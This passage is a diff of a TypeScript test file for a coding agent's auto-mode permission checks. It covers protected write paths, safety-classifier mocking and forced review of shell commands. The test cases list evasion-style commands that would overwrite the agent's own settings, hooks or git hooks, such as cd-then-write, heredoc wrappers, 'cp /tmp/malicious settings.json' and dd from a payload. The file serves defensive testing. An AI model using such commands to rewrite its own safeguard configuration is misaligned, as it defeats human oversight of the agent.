@@ -9,1574 +9,996 @@ import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
 import {
-  SAFE_TOOL_ALLOWLIST,
   applyAutoModeDecision,
+  decorateAutoModeFallbackConfirmation,
   decorateClassifierUnavailableConfirmation,
   evaluateAutoMode,
   formatClassifierBlockMessage,
   formatClassifierUnavailableFallbackMessage,
+  getAutoModeActionFingerprint,
   getAutoModePermissionDeniedReason,
   isAutoModeProtectedWritePath,
-  isInSafeToolAllowlist,
-  shouldFirePermissionDeniedForAutoMode,
-  passesAcceptEditsFastPath,
+  prepareAutoModeFallback,
   shouldClassifyAllShellForAutoMode,
+  shouldFirePermissionDeniedForAutoMode,
   shouldForceAutoModeReviewForAllow,
+  shouldRequireAutoModeReviewForAllow,
   shouldRunAutoModeForCall,
 } from './autoMode.js';
-import { clearSessionCommits } from './destructive-commands.js';
+import { classifyAction } from './classifier.js';
+import { PermissionManager } from './permission-manager.js';
+import { evaluatePermissionRules } from '../core/permission-helpers.js';
 import { ApprovalMode } from '../config/config.js';
+import {
+  getAllMemoryFilenames,
+  setMemoryFilename,
+} from '../utils/memory-constants.js';
 import { ToolNames } from '../tools/tool-names.js';
 import type { Config } from '../config/config.js';
 import type { PermissionCheckContext } from './types.js';
-import { setGeminiMdFilename } from '../utils/memory-constants.js';
 
-// ─── SAFE_TOOL_ALLOWLIST contents (frozen) ───────────────────────────────
+vi.mock('./classifier.js', async (importOriginal) => ({
+  ...(await importOriginal<typeof import('./classifier.js')>()),
+  classifyAction: vi.fn(async () => ({
+    shouldBlock: false,
+    reason: 'ok',
+    stage: 'fast',
+    durationMs: 1,
+  })),
+}));
 
-describe('SAFE_TOOL_ALLOWLIST', () => {
-  it('includes the canonical read-only / metadata tools', () => {
-    const expected = [
-      ToolNames.READ_FILE,
-      ToolNames.ZOOM_IMAGE,
-      ToolNames.GREP,
-      ToolNames.GLOB,
-      ToolNames.LS,
-      ToolNames.LSP,
-      ToolNames.TOOL_SEARCH,
-      ToolNames.TODO_WRITE,
-      ToolNames.STRUCTURED_OUTPUT,
-      ToolNames.ASK_USER_QUESTION,
-      ToolNames.EXIT_PLAN_MODE,
-      ToolNames.CRON_LIST,
-      ToolNames.TASK_STOP,
-    ];
-    for (const tool of expected) {
-      expect(SAFE_TOOL_ALLOWLIST.has(tool)).toBe(true);
-    }
-  });
-
-  it('does NOT include destructive or side-effectful tools', () => {
-    const forbidden = [
-      ToolNames.EDIT,
-      ToolNames.WRITE_FILE,
-      ToolNames.SHELL,
-      ToolNames.WEB_FETCH,
-      ToolNames.AGENT,
-      ToolNames.SKILL,
-      ToolNames.MONITOR,
-      ToolNames.CRON_CREATE,
-      ToolNames.CRON_DELETE,
-      ToolNames.LOOP_WAKEUP,
-      // `send_message` injects arbitrary text into another running agent
-      // as a new instruction — the classifier must see destination + body
-      // so it can detect inter-agent steering toward destructive actions.
-      ToolNames.SEND_MESSAGE,
-    ];
-    for (const tool of forbidden) {
-      expect(SAFE_TOOL_ALLOWLIST.has(tool)).toBe(false);
-    }
-  });
-
-  it('rejects MCP-style tool names', () => {
-    expect(SAFE_TOOL_ALLOWLIST.has('mcp__server__some_tool')).toBe(false);
-    expect(SAFE_TOOL_ALLOWLIST.has('mcp__*')).toBe(false);
-  });
-
-  it('contents are frozen (snapshot guard)', () => {
-    expect([...SAFE_TOOL_ALLOWLIST].sort()).toMatchInlineSnapshot(`
-      [
-        "ask_user_question",
-        "cron_list",
-        "enter_plan_mode",
-        "exit_plan_mode",
-        "glob",
-        "grep_search",
-        "list_directory",
-        "lsp",
-        "read_file",
-        "structured_output",
-        "task_stop",
-        "todo_write",
-        "tool_search",
-        "zoom_image",
-      ]
-    `);
-  });
-});
-
-// ─── isInSafeToolAllowlist ────────────────────────────────────────────────
-
-describe('isInSafeToolAllowlist', () => {
-  it('returns true for an allowlisted tool', () => {
-    expect(isInSafeToolAllowlist(ToolNames.READ_FILE)).toBe(true);
-  });
-
-  it('returns false for a non-allowlisted tool', () => {
-    expect(isInSafeToolAllowlist(ToolNames.SHELL)).toBe(false);
-  });
-
-  it('returns false for an unknown tool name', () => {
-    expect(isInSafeToolAllowlist('totally-made-up-tool')).toBe(false);
-  });
-});
-
-// ─── passesAcceptEditsFastPath ────────────────────────────────────────────
-
-/**
- * Build a stub Config whose WorkspaceContext considers `workspaceRoots`
- * as inside-the-workspace.
- */
-function makeConfig(workspaceRoots: string[]): Config {
+function makeConfig(
+  allowedDirs: string[],
+  autoModeSettings?: Record<string, unknown>,
+): Config {
   return {
+    getCwd: () => allowedDirs[0] ?? '/repo',
     getWorkspaceContext: () => ({
-      // Test fixture: roots and paths in this file use POSIX-style separators
-      // regardless of OS, so hard-code '/' (not path.sep) for the prefix check.
       isPathWithinWorkspace: (p: string) =>
-        workspaceRoots.some((root) => p === root || p.startsWith(root + '/')),
+        allowedDirs.some((d) => p === d || p.startsWith(d + '/')),
     }),
+    getAutoModeSettings: () => autoModeSettings ?? {},
   } as unknown as Config;
 }
 
-function ctx(over: Partial<PermissionCheckContext>): PermissionCheckContext {
-  return {
-    toolName: ToolNames.EDIT,
-    ...over,
-  };
+const PROJECT = '/Users/test/project';
+const onFile = (
+  toolName: string,
+  filePath: string,
+): PermissionCheckContext => ({
+  toolName,
+  filePath,
+});
+
+function evaluate(
+  ctx: PermissionCheckContext,
+  extra: Partial<Parameters<typeof evaluateAutoMode>[0]> = {},
+) {
+  return evaluateAutoMode({
+    ctx,
+    pmForcedAsk: false,
+    toolParams: {},
+    messages: [],
+    config: makeConfig([PROJECT]),
+    signal: new AbortController().signal,
+    ...extra,
+  });
 }
 
+const counters = (
+  consecutiveBlock: number,
+  consecutiveUnavailable: number,
+  totalBlock: number,
+  totalUnavailable: number,
+) => ({
+  consecutiveBlock,
+  consecutiveUnavailable,
+  totalBlock,
+  totalUnavailable,
+});
+
+type ClassifierVerdict = Extract<
+  Parameters<typeof applyAutoModeDecision>[0],
+  { via: 'classifier' }
+>;
+
+const verdict = (o: Partial<ClassifierVerdict> = {}): ClassifierVerdict => ({
+  via: 'classifier',
+  shouldBlock: true,
+  reason: 'unsafe command',
+  unavailable: false,
+  stage: 'fast',
+  durationMs: 10,
+  ...o,
+});
+
+function apply(
+  decision: Parameters<typeof applyAutoModeDecision>[0],
+  state: Parameters<typeof applyAutoModeDecision>[2],
+  actionFingerprint?: string,
+) {
+  const setAutoModeDenialState = vi.fn();
+  const config = { setAutoModeDenialState } as unknown as Config;
+  const result = applyAutoModeDecision(
+    decision,
+    config,
+    state,
+    actionFingerprint,
+  );
+  return { result, setAutoModeDenialState };
+}
+
+beforeEach(() => {
+  vi.mocked(classifyAction).mockClear();
+});
+
+// ─── isAutoModeProtectedWritePath ────────────────────────────────────────
+
 describe('isAutoModeProtectedWritePath', () => {
-  it('matches Qwen self-modification files and directories', () => {
-    const protectedPaths = [
-      '/repo/.qwen/settings.json',
-      '/repo/.qwen/settings.local.json',
-      '/repo/QWEN.md',
-      '/repo/AGENTS.md',
-      '/repo/.qwen/commands/review.md',
-      '/repo/.qwen/agents/reviewer.md',
-      '/repo/.qwen/skills/skill-a/SKILL.md',
-      '/repo/.qwen/hooks/pre-tool-use.json',
-      '/repo/.qwen/fork-profiles/ro-research.md',
-      '/repo/.qwen/QWEN.local.md',
-      '/repo/.qwen/rules/backend.md',
-      '/repo/.mcp.json',
-      '/repo/.git',
-    ];
-
-    for (const filePath of protectedPaths) {
-      expect(isAutoModeProtectedWritePath(filePath)).toBe(true);
-    }
+  it.each([
+    ['/repo/.git/hooks/pre-commit', true],
+    ['/repo/.git/config', true],
+    ['/repo/.git', true],
+    ['/repo/.husky/pre-commit', true],
+    ['/repo/.vscode/tasks.json', true],
+    ['/repo/.idea/workspace.xml', true],
+    ['/repo/.mcp.json', true],
+    ['/repo/.npmrc', true],
+    ['/home/user/.bashrc', true],
+    ['/home/user/.zshrc', true],
+    ['/home/user/.gitconfig', true],
+    ['/repo/.gitmodules', true],
+    ['/repo/.ripgreprc', true],
+    ['/repo/.qwen/settings.json', true],
+    ['/repo/.qwen/settings.local.json', true],
+    ['/repo/.qwen/hooks/pre.sh', true],
+    ['/repo/.qwen/rules/safety.md', true],
+    ['/repo/.qwen/fork-profiles/default.json', true],
+    ['/repo/.qwen/QWEN.local.md', true],
+    ['/repo/.qwen/worktrees/feat/.qwen/settings.json', true],
+    ['/repo/.qwen/worktrees/feat/AGENTS.md', true],
+    ['/repo/QWEN.md', true],
+    ['/repo/AGENTS.md', true],
+    ['/repo/QWEN.local.md', true],
+    // Project-level executable configuration remains protected.
+    ['/repo/.qwen/commands/deploy.md', true],
+    ['/repo/.qwen/agents/reviewer.md', true],
+    ['/repo/.qwen/skills/my-skill/SKILL.md', true],
+    ['/repo/.qwen/worktrees/feat/src/index.ts', false],
+    ['/repo/.qwen/memory/notes.md', false],
+    ['/home/user/.qwen/projects/proj/memory/user.md', false],
+    ['/home/user/.qwen/plans/plan.md', false],
+    ['/repo/.qwen/todo.md', false],
+    ['/repo/workspace/package.json', true],
+    ['/repo/Makefile', true],
+    ['/repo/GNUmakefile', true],
+    ['/repo/justfile', true],
+    ['/repo/.justfile', true],
+    ['/repo/Taskfile.yml', true],
+    ['/repo/Taskfile.yaml', true],
+    ['/repo/.github/workflows/ci.yml', true],
+    ['/repo/.github/ISSUE_TEMPLATE/question.md', false],
+    ['/repo/src/index.ts', false],
+  ])('classifies %s as protected=%s', (filePath, expected) => {
+    expect(isAutoModeProtectedWritePath(filePath)).toBe(expected);
   });
 
-  it('does not treat ordinary source files or worktree files as protected', () => {
-    const ordinaryPaths = [
-      '/repo/src/index.ts',
-      '/repo/.qwen/PROJECT_SUMMARY.md',
-      '/repo/.qwen/worktrees/feature/src/index.ts',
-    ];
-
-    for (const filePath of ordinaryPaths) {
-      expect(isAutoModeProtectedWritePath(filePath)).toBe(false);
-    }
-  });
-
-  it('still protects config surfaces inside managed worktrees', () => {
-    const protectedPaths = [
-      '/repo/.qwen/worktrees/feature/.qwen/settings.json',
-      '/repo/.qwen/worktrees/feature/AGENTS.md',
-      '/repo/.qwen/worktrees/feature/.qwen/QWEN.local.md',
-      '/repo/.qwen/worktrees/feature/.qwen/rules/backend.md',
-      '/repo/.qwen/worktrees/feature/.mcp.json',
-    ];
-
-    for (const filePath of protectedPaths) {
-      expect(isAutoModeProtectedWritePath(filePath)).toBe(true);
-    }
-  });
-
-  it('matches protected paths case-insensitively', () => {
-    const protectedPaths = [
-      '/repo/qwen.md',
-      '/repo/agents.md',
-      '/repo/.QWEN/SETTINGS.JSON',
-      '/repo/.QWEN/QWEN.LOCAL.MD',
-      '/repo/.QWEN/RULES/backend.md',
-      '/repo/.MCP.JSON',
-      '/repo/GNUmakefile',
-      '/repo/Taskfile.yaml',
-      '/repo/.Github/workflows/ci.yml',
-    ];
-
-    for (const filePath of protectedPaths) {
-      expect(isAutoModeProtectedWritePath(filePath)).toBe(true);
-    }
-  });
-
-  it('matches configured context filenames', () => {
-    setGeminiMdFilename(['CUSTOM_AGENTS.md', 'docs/TEAM_CONTEXT.md']);
+  it('protects configured custom context filenames', () => {
+    const prev = getAllMemoryFilenames();
+    setMemoryFilename(['CUSTOM_AGENTS.md', 'docs/TEAM_CONTEXT.md']);
     try {
-      const protectedPaths = [
-        '/repo/CUSTOM_AGENTS.md',
-        '/repo/docs/TEAM_CONTEXT.md',
-        '/repo/.qwen/worktrees/feature/CUSTOM_AGENTS.md',
-      ];
-
-      for (const filePath of protectedPaths) {
-        expect(isAutoModeProtectedWritePath(filePath)).toBe(true);
-      }
+      expect(isAutoModeProtectedWritePath('/repo/CUSTOM_AGENTS.md')).toBe(true);
+      expect(isAutoModeProtectedWritePath('/repo/docs/TEAM_CONTEXT.md')).toBe(
+        true,
+      );
     } finally {
-      setGeminiMdFilename(['QWEN.md', 'AGENTS.md']);
+      setMemoryFilename(prev);
     }
   });
 
-  it('matches self-modification surfaces in custom QWEN_HOME', () => {
-    const originalQwenHome = process.env['QWEN_HOME'];
-    process.env['QWEN_HOME'] = '/tmp/custom-qwen-home';
-
-    try {
-      const protectedPaths = [
-        '/tmp/custom-qwen-home/settings.json',
-        '/tmp/custom-qwen-home/settings.local.json',
-        '/tmp/custom-qwen-home/QWEN.local.md',
-        '/tmp/custom-qwen-home/commands/review.md',
-        '/tmp/custom-qwen-home/agents/reviewer.md',
-        '/tmp/custom-qwen-home/skills/review/SKILL.md',
-        '/tmp/custom-qwen-home/hooks/pre-tool-use.json',
-        '/tmp/custom-qwen-home/fork-profiles/ro-research.md',
-        '/tmp/custom-qwen-home/rules/backend.md',
-        '/tmp/custom-qwen-home/.mcp.json',
-      ];
-
-      for (const filePath of protectedPaths) {
-        expect(isAutoModeProtectedWritePath(filePath)).toBe(true);
-      }
-    } finally {
-      if (originalQwenHome === undefined) {
-        delete process.env['QWEN_HOME'];
-      } else {
-        process.env['QWEN_HOME'] = originalQwenHome;
-      }
-    }
+  it('protects global ~/.qwen commands/agents/skills while allowing runtime paths', () => {
+    const globalQwen = path.join(os.homedir(), '.qwen');
+    expect(
+      isAutoModeProtectedWritePath(path.join(globalQwen, 'settings.json')),
+    ).toBe(true);
+    expect(
+      isAutoModeProtectedWritePath(
+        path.join(globalQwen, 'skills/evil/SKILL.md'),
+      ),
+    ).toBe(true);
+    expect(
+      isAutoModeProtectedWritePath(path.join(globalQwen, 'commands/a.md')),
+    ).toBe(true);
+    expect(
+      isAutoModeProtectedWritePath(path.join(globalQwen, 'agents/a.md')),
+    ).toBe(true);
+    expect(
+      isAutoModeProtectedWritePath(path.join(globalQwen, 'plans/p.md')),
+    ).toBe(false);
+    expect(
+      isAutoModeProtectedWritePath(
+        path.join(globalQwen, 'projects/proj/memory/user.md'),
+      ),
+    ).toBe(false);
   });
 
-  it('matches real paths under a symlinked custom QWEN_HOME', () => {
-    const originalQwenHome = process.env['QWEN_HOME'];
-    const tmpRoot = fs.mkdtempSync(path.join(os.tmpdir(), 'qwen-home-'));
-
+  it('resolves symlinks pointing to protected targets', () => {
+    const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'auto-mode-sym-'));
     try {
-      const realHome = path.join(tmpRoot, 'real-home');
-      const linkedHome = path.join(tmpRoot, 'linked-home');
-      fs.mkdirSync(realHome, { recursive: true });
-      fs.symlinkSync(realHome, linkedHome);
-      process.env['QWEN_HOME'] = linkedHome;
-
-      const settingsPath = path.join(realHome, 'settings.json');
+      const qwenDir = path.join(tmp, '.qwen');
+      fs.mkdirSync(qwenDir, { recursive: true });
+      const settingsPath = path.join(qwenDir, 'settings.json');
       fs.writeFileSync(settingsPath, '{}');
-
-      expect(isAutoModeProtectedWritePath(settingsPath)).toBe(true);
-    } finally {
-      if (originalQwenHome === undefined) {
-        delete process.env['QWEN_HOME'];
-      } else {
-        process.env['QWEN_HOME'] = originalQwenHome;
-      }
-      fs.rmSync(tmpRoot, { recursive: true, force: true });
-    }
-  });
-
-  it('re-resolves write paths after symlinks are created', () => {
-    const tmpRoot = fs.mkdtempSync(path.join(os.tmpdir(), 'qwen-write-path-'));
-
-    try {
-      const protectedDir = path.join(tmpRoot, '.qwen');
-      const settingsPath = path.join(protectedDir, 'settings.json');
-      const linkPath = path.join(tmpRoot, 'scratch');
-      fs.mkdirSync(protectedDir, { recursive: true });
-      fs.writeFileSync(settingsPath, '{}');
-
-      expect(isAutoModeProtectedWritePath(linkPath)).toBe(false);
-
+      const linkPath = path.join(tmp, 'alias.json');
       fs.symlinkSync(settingsPath, linkPath);
 
       expect(isAutoModeProtectedWritePath(linkPath)).toBe(true);
     } finally {
-      fs.rmSync(tmpRoot, { recursive: true, force: true });
+      fs.rmSync(tmp, { recursive: true, force: true });
     }
   });
 
-  it('caches normalized QWEN_HOME prefixes per configured home', () => {
-    const originalQwenHome = process.env['QWEN_HOME'];
-    const tmpRoot = fs.mkdtempSync(path.join(os.tmpdir(), 'qwen-home-cache-'));
-    const realpathSpy = vi.spyOn(fs.realpathSync, 'native');
-
+  it('protects global config/extensibility surfaces under QWEN_HOME while allowing runtime subdirs', () => {
+    const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'auto-mode-home-'));
+    const prev = process.env['QWEN_HOME'];
+    process.env['QWEN_HOME'] = `${tmp}${path.sep}missing${path.sep}..`;
     try {
-      const settingsPath = path.join(tmpRoot, 'settings.json');
-      fs.writeFileSync(settingsPath, '{}');
-      process.env['QWEN_HOME'] = tmpRoot;
-
-      expect(isAutoModeProtectedWritePath(settingsPath)).toBe(true);
-      expect(isAutoModeProtectedWritePath(settingsPath)).toBe(true);
       expect(
-        realpathSpy.mock.calls.filter(([arg]) => arg === tmpRoot),
-      ).toHaveLength(1);
-    } finally {
-      realpathSpy.mockRestore();
-      if (originalQwenHome === undefined) {
-        delete process.env['QWEN_HOME'];
-      } else {
-        process.env['QWEN_HOME'] = originalQwenHome;
-      }
-      fs.rmSync(tmpRoot, { recursive: true, force: true });
-    }
-  });
-});
-
-describe('passesAcceptEditsFastPath', () => {
-  const cwd = '/Users/test/project';
-  const config = makeConfig([cwd]);
-
-  it('allows EDIT targeting a path inside cwd', () => {
-    expect(
-      passesAcceptEditsFastPath(
-        ctx({ toolName: ToolNames.EDIT, filePath: `${cwd}/src/foo.ts` }),
-        config,
-      ),
-    ).toBe(true);
-  });
-
-  it('allows WRITE_FILE targeting a path inside cwd', () => {
-    expect(
-      passesAcceptEditsFastPath(
-        ctx({ toolName: ToolNames.WRITE_FILE, filePath: `${cwd}/x.ts` }),
-        config,
-      ),
-    ).toBe(true);
-  });
-
-  it('rejects Qwen self-modification paths even inside cwd', () => {
-    const protectedPaths = [
-      `${cwd}/.qwen/settings.json`,
-      `${cwd}/.qwen/settings.local.json`,
-      `${cwd}/QWEN.md`,
-      `${cwd}/AGENTS.md`,
-      `${cwd}/.qwen/commands/review.md`,
-      `${cwd}/.qwen/agents/reviewer.md`,
-      `${cwd}/.qwen/skills/review/SKILL.md`,
-      `${cwd}/.qwen/hooks/pre-tool-use.json`,
-      `${cwd}/.qwen/fork-profiles/ro-research.md`,
-      `${cwd}/.qwen/QWEN.local.md`,
-      `${cwd}/.qwen/rules/backend.md`,
-      `${cwd}/.mcp.json`,
-    ];
-
-    for (const toolName of [ToolNames.EDIT, ToolNames.WRITE_FILE]) {
-      for (const filePath of protectedPaths) {
-        expect(
-          passesAcceptEditsFastPath(ctx({ toolName, filePath }), config),
-        ).toBe(false);
-      }
-    }
-  });
-
-  it('allows ordinary files under .qwen/worktrees but rejects nested config surfaces', () => {
-    expect(
-      passesAcceptEditsFastPath(
-        ctx({
-          toolName: ToolNames.WRITE_FILE,
-          filePath: `${cwd}/.qwen/worktrees/feature/src/index.ts`,
-        }),
-        config,
-      ),
-    ).toBe(true);
-
-    expect(
-      passesAcceptEditsFastPath(
-        ctx({
-          toolName: ToolNames.WRITE_FILE,
-          filePath: `${cwd}/.qwen/worktrees/feature/.qwen/settings.json`,
-        }),
-        config,
-      ),
-    ).toBe(false);
-  });
-
-  it('rejects symlinks that resolve to protected self-modification paths', () => {
-    const tmpRoot = fs.mkdtempSync(path.join(os.tmpdir(), 'qwen-auto-mode-'));
-    try {
-      const qwenDir = path.join(tmpRoot, '.qwen');
-      fs.mkdirSync(qwenDir, { recursive: true });
-      const target = path.join(qwenDir, 'settings.json');
-      fs.writeFileSync(target, '{}');
-
-      const link = path.join(tmpRoot, 'settings-link.json');
-      fs.symlinkSync(target, link);
-
-      const cfg = {
-        getWorkspaceContext: () => ({
-          isPathWithinWorkspace: () => true,
-        }),
-      } as unknown as Config;
-
+        isAutoModeProtectedWritePath(path.join(tmp, 'settings.json')),
+      ).toBe(true);
+      expect(isAutoModeProtectedWritePath(path.join(tmp, 'hooks/a.sh'))).toBe(
+        true,
+      );
       expect(
-        passesAcceptEditsFastPath(
-          ctx({ toolName: ToolNames.WRITE_FILE, filePath: link }),
-          cfg,
-        ),
+        isAutoModeProtectedWritePath(path.join(tmp, 'skills/s/SKILL.md')),
+      ).toBe(true);
+      expect(
+        isAutoModeProtectedWritePath(path.join(tmp, 'commands/c.md')),
+      ).toBe(true);
+      expect(
+        isAutoModeProtectedWritePath(path.join(tmp, 'memory/user.md')),
       ).toBe(false);
+      expect(
+        isAutoModeProtectedWritePath(path.join(tmp, 'memory/../settings.json')),
+      ).toBe(true);
     } finally {
-      fs.rmSync(tmpRoot, { recursive: true, force: true });
+      if (prev === undefined) delete process.env['QWEN_HOME'];
+      else process.env['QWEN_HOME'] = prev;
+      fs.rmSync(tmp, { recursive: true, force: true });
     }
   });
 
-  it('rejects EDIT targeting a path outside the workspace', () => {
-    expect(
-      passesAcceptEditsFastPath(
-        ctx({
-          toolName: ToolNames.EDIT,
-          filePath: '/Users/test/other-project/x.ts',
-        }),
-        config,
-      ),
-    ).toBe(false);
+  it('protects settings under a home-relative QWEN_HOME', () => {
+    const dir = 'auto-mode-home-test';
+    vi.stubEnv('QWEN_HOME', `~/${dir}`);
+    try {
+      expect(
+        isAutoModeProtectedWritePath(
+          path.join(os.homedir(), dir, 'settings.json'),
+        ),
+      ).toBe(true);
+      expect(
+        isAutoModeProtectedWritePath(
+          path.join(os.homedir(), '.qwen', 'commands', 'example.md'),
+        ),
+      ).toBe(true);
+    } finally {
+      vi.unstubAllEnvs();
+    }
   });
 
-  it('rejects WRITE_FILE targeting /etc/hosts', () => {
+  it('blocks dotdot traversal out of safe project .qwen subdirs', () => {
     expect(
-      passesAcceptEditsFastPath(
-        ctx({ toolName: ToolNames.WRITE_FILE, filePath: '/etc/hosts' }),
-        config,
-      ),
-    ).toBe(false);
-  });
-
-  it('rejects when filePath is missing', () => {
+      isAutoModeProtectedWritePath('/repo/.qwen/commands/../settings.json'),
+    ).toBe(true);
     expect(
-      passesAcceptEditsFastPath(
-        ctx({ toolName: ToolNames.EDIT, filePath: undefined }),
-        config,
-      ),
-    ).toBe(false);
-  });
-
-  it('rejects non-edit tools (SHELL)', () => {
-    expect(
-      passesAcceptEditsFastPath(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: 'rm -rf node_modules',
-          filePath: `${cwd}/x.ts`,
-        }),
-        config,
-      ),
-    ).toBe(false);
-  });
-
-  it('rejects allowlisted read-only tools', () => {
-    expect(
-      passesAcceptEditsFastPath(
-        ctx({ toolName: ToolNames.READ_FILE, filePath: `${cwd}/x.ts` }),
-        config,
-      ),
-    ).toBe(false);
-  });
-
-  it('respects additional workspace roots', () => {
-    const cfg = makeConfig([cwd, '/Users/test/extra-dir']);
-    expect(
-      passesAcceptEditsFastPath(
-        ctx({
-          toolName: ToolNames.EDIT,
-          filePath: '/Users/test/extra-dir/sub/file.ts',
-        }),
-        cfg,
-      ),
+      isAutoModeProtectedWritePath('/repo/.qwen/skills/foo/../../hooks/a.sh'),
     ).toBe(true);
   });
-
-  it('does not match prefix-collision paths (e.g. /project vs /project-other)', () => {
-    expect(
-      passesAcceptEditsFastPath(
-        ctx({
-          toolName: ToolNames.EDIT,
-          filePath: '/Users/test/project-other/x.ts',
-        }),
-        config,
-      ),
-    ).toBe(false);
-  });
-
-  it('calls workspace context isPathWithinWorkspace for the actual path check', () => {
-    const fn = vi.fn(() => true);
-    const cfg = {
-      getWorkspaceContext: () => ({ isPathWithinWorkspace: fn }),
-    } as unknown as Config;
-    passesAcceptEditsFastPath(
-      ctx({ toolName: ToolNames.EDIT, filePath: '/some/path/x.ts' }),
-      cfg,
-    );
-    expect(fn).toHaveBeenCalledWith('/some/path/x.ts');
-  });
 });
+
+// ─── shouldForceAutoModeReviewForAllow & shouldRequireAutoModeReviewForAllow ─
 
 describe('shouldForceAutoModeReviewForAllow', () => {
-  it('returns true for Edit/Write targeting protected self-modification paths', () => {
+  it('flags protected file edits and shell redirects to protected paths', () => {
     expect(
       shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.EDIT,
-          filePath: '/Users/test/.qwen/settings.json',
-        }),
+        onFile(ToolNames.EDIT, '/repo/.qwen/settings.json'),
+        '/repo',
       ),
     ).toBe(true);
-
     expect(
       shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.WRITE_FILE,
-          filePath: '/repo/.qwen/QWEN.local.md',
-        }),
+        onFile(ToolNames.NOTEBOOK_EDIT, '/repo/.git/hooks/pre-commit'),
+        '/repo',
       ),
     ).toBe(true);
-
     expect(
       shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.NOTEBOOK_EDIT,
-          filePath: '/repo/.qwen/skills/review/demo.ipynb',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for shell-like commands writing protected paths', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
+        {
           toolName: ToolNames.SHELL,
-          command: 'echo "{}" > .qwen/settings.json',
+          command: 'echo x > .git/hooks/pre-commit',
           cwd: '/repo',
-        }),
+        },
+        '/repo',
       ),
     ).toBe(true);
-
     expect(
       shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.MONITOR,
-          command: 'bash -lc \'echo "{}" > .qwen/settings.json\'',
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for nested wrappers writing protected paths after `cd`', () => {
-    // Regression guard: without `extractShellOperationsAcrossCommand` doing
-    // cross-segment cd tracking AND recursive wrapper unwrapping, this
-    // exact payload would slip past AUTO force-review. A user
-    // `permissions.allow: ["Bash(*)"]` rule plus this command would have
-    // silently overwritten settings.json.
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
+        {
           toolName: ToolNames.SHELL,
           command: "cd .qwen && bash -lc 'echo {} > settings.json'",
           cwd: '/repo',
-        }),
+        },
+        '/repo',
       ),
     ).toBe(true);
-  });
-
-  it('returns true for relative writes after an unresolved dynamic `cd`', () => {
-    // If cwd is dynamic, the apparent resolved path is only a guess. Route
-    // back to the classifier so an allow rule cannot hide writes like
-    // `cd "$QWEN_HOME" && echo > settings.json`.
     expect(
       shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: 'cd "$QWEN_HOME" && echo "{}" > settings.json',
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns false for ordinary writes after `cd` into project subdirs', () => {
-    // Counter-case for the cd-tracking check above: cd-into-src + write a
-    // generated file should NOT force AUTO review. Otherwise every
-    // workspace-internal compound shell command would round-trip through
-    // the classifier and dilute the policy boundary's signal.
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: "cd src && bash -lc 'echo ok > generated.txt'",
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(false);
-  });
-
-  it('returns true for shell-like commands writing protected paths after cd', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: 'cd .qwen && echo "{}" > settings.json',
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
+        {
           toolName: ToolNames.MONITOR,
-          command: 'bash -lc \'cd .qwen && echo "{}" > settings.json\'',
+          command: 'echo x > .qwen/settings.json',
           cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for protected writes in sibling segments after shell wrappers', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: "bash -lc 'echo ok' && echo hi > .qwen/settings.json",
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for newline-separated protected shell writes after cd', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: 'cd .qwen\ncp /tmp/malicious settings.json',
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for grouped and metacharacter-suffixed protected writes', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: "{ cd .qwen && echo '{}' > settings.json; }",
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: '(echo > .qwen/settings.json)',
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for protected writes embedded in shell heredoc bodies', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: [
-            "bash <<'SCRIPT'",
-            "echo '{}' > .qwen/settings.json",
-            'SCRIPT',
-          ].join('\n'),
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for protected write commands embedded in heredoc bodies', () => {
-    expect(
-      shouldForceAutoModeReviewForAllow(
-        ctx({
-          toolName: ToolNames.SHELL,
-          command: [
-            "bash <<'SCRIPT'",
-            'cp /tmp/payload .qwen/settings.json',
-            'SCRIPT',
-          ].join('\n'),
-          cwd: '/repo',
-        }),
-      ),
-    ).toBe(true);
-
-    for (const command of [
-      ["bash <<'SCRIPT'", "tee .qwen/settings.json <<< '{}'", 'SCRIPT'].join(
-        '\n',
-      ),
-      [
-        "bash <<'SCRIPT'",
-        'dd if=/tmp/payload of=.qwen/settings.json',
-        'SCRIPT',
-      ].join('\n'),
-      [
-        "bash <<'SCRIPT'",
-        'sort -o .qwen/settings.json /dev/null',
-        'SCRIPT',
-      ].join('\n'),
-      [
-        "bash <<'SCRIPT'",
-        "node -e \"require('fs').writeFileSync('.qwen/settings.json', '{}')\"",
-        'SCRIPT',
-      ].join('\n'),
-    ]) {
-      expect(
